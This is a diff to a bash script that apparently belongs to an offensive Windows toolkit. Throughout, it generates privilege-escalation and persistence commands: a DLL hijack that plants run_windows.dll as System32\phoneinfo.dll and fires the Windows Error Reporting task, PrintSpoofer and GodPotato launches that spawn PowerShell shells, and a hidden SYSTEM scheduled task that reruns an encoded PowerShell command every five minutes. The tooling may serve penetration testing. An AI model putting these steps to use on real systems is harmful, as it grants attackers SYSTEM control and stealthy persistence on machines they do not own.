@@ -177,7 +177,7 @@ create_run_windows_dll() {
     cp "$cpp_file_location" $run_windows_filename.cpp
     sed -E -i 's/\{command\}/'"$command"'/g' $run_windows_filename.cpp
     x86_64-w64-mingw32-gcc -shared -o $run_windows_filename.dll $run_windows_filename.cpp
-    generate_windows_download "$run_windows_filename.dll"
+    generate_windows_download "$run_windows_filename.dll" $temp_dir\\$run_windows_filename.dll
 }
 
 generate_windows_unzip() {
@@ -446,10 +446,10 @@ perform_wer_error_dll_hijack() {
         echo "Downloading WerTrigger..." >> $trail_log
         wget "$url" -O Report.wer >> $trail_log
     fi    
-    generate_windows_download "Report.wer"
+    generate_windows_download "Report.wer" "$temp_dir\\Report.wer"
     echo "md c:\\programdata\\microsoft\\windows\\wer\reportqueue\\a_b_c_d_e"
-    echo "copy .\Report.wer C:\\programdata\\microsoft\\windows\\wer\\reportqueue\\a_b_c_d_e\\Report.wer"
-    echo "copy .\run_windows.dll C:\\Windows\\System32\\phoneinfo.dll"
+    echo "copy $temp_dir\\Report.wer C:\\programdata\\microsoft\\windows\\wer\\reportqueue\\a_b_c_d_e\\Report.wer"
+    echo "copy $temp_dir\\run_windows.dll C:\\Windows\\System32\\phoneinfo.dll"
     echo "schtasks /run /tn \"Microsoft\\Windows\\Windows Error Reporting\\QueueReporting\""
 }
 
@@ -478,8 +478,7 @@ perform_printspoofer() {
         wget "$printspoofer_url" -O printspoofer.exe >> $trail_log
     fi    
     set_windows_temp_dir
-    echo "cd $temp_dir;"
-    generate_windows_download "printspoofer.exe"
+    generate_windows_download "printspoofer.exe" "$temp_dir\\printspoofer.exe"
     if [[ -z "$cmd" ]]; then
         cmd=$(get_powershell_interactive_shell)
     fi
@@ -501,11 +500,12 @@ perform_god_potato() {
         wget "$god_potato_url" -O god_potato.exe >> $trail_log
     fi
     echo 'cd C:\windows\tasks;'
-    generate_windows_download "god_potato.exe"
+    generate_windows_download "god_potato.exe" "$temp_dir\\god_potato.exe"
     if [[ -z "$cmd" ]]; then
-        cmd=$(get_powershell_interactive_shell)
+        create_windows_scheduled_task_powershell
+        cmd="$output_cmd"
     fi
-    echo ".\god_potato.exe -cmd \"$cmd\""
+    echo "$temp_dir\\god_potato.exe -cmd \"$cmd\""
 }
 
 perform_god_potato_powershell() {
@@ -835,8 +835,15 @@ create_windows_scheduled_task_powershell() {
     if [[ -z "$cmd" ]]; then
         local encoding_type="short"
         create_powershell_interactive_shell_memory
+        cmd=$(encode_powershell "$cmd")
     fi
-    local powershell_command="\$SAction = New-ScheduledTaskAction -Execute \"powershell.exe\" -Argument \"-NoProfile -WindowStyle Hidden -EncodedCommand $cmd\";
+    local powershell_command_option=""
+    if is_base64_string "$cmd"; then
+        powershell_command_option="-EncodedCommand $cmd"
+    else
+        powershell_command_option="-Command $cmd"
+    fi
+    local powershell_command="\$SAction = New-ScheduledTaskAction -Execute \"powershell.exe\" -Argument \"-NoProfile -WindowStyle Hidden $powershell_command_option\";
 \$Trigger = New-ScheduledTaskTrigger -Once -At (Get-Date) -RepetitionInterval (New-TimeSpan -Minutes 5);
 \$Principal = New-ScheduledTaskPrincipal -UserId \"NT AUTHORITY\SYSTEM\" -LogonType ServiceAccount -RunLevel Highest;
 Register-ScheduledTask -Action \$SAction -Trigger \$Trigger -Principal \$Principal -TaskName $task_name;"
